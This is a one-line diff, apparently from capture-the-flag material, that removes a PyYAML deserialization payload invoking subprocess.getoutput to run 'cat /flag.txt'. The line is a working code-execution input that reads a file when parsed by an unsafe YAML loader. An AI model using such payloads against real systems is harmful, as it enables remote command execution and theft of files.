@@ -1,1 +1,0 @@
-!!python/object/apply:subprocess.getoutput ["cat /flag.txt"]
